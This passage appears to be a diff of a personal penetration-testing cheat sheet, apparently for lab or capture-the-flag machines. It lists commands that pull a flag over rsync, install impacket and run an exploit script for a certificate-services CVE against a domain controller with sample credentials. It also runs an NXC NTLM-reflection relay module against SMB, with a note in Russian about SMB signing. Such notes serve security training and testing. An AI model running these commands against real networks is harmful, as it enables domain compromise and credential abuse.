@@ -2095,7 +2095,8 @@ rsync 10.129.228.37::public/flag.txt flag.txt
 		https://github.com/marcgoam/CVE-2026-54121-CertiGhost
 		sudo pip install --break-system-packages git+https://github.com/fortra/impacket.git cryptography pyasn1 asn1crypto pycryptodome dnspython
 		sudo python3 certighost.py -d lab.local -u max -p 'P@ssword123!' --dc-ip 192.168.0.200
-
+		sudo python3 certighost.py -d lab.local -u max -p 'P@ssword123!' --dc-ip 192.168.56.109  --ca-ip 192.168.56.110
+		
 # (CVE-2025-33073) reflected-ntlm-relay
 	nxc smb 192.168.0.100 -u 'max' -p 'P@ssword123' -M ntlm_reflection
 	1. Проверьте статус подписи SMB и уязвимости, связанные с принуждением: подпись smb должна быть отключена
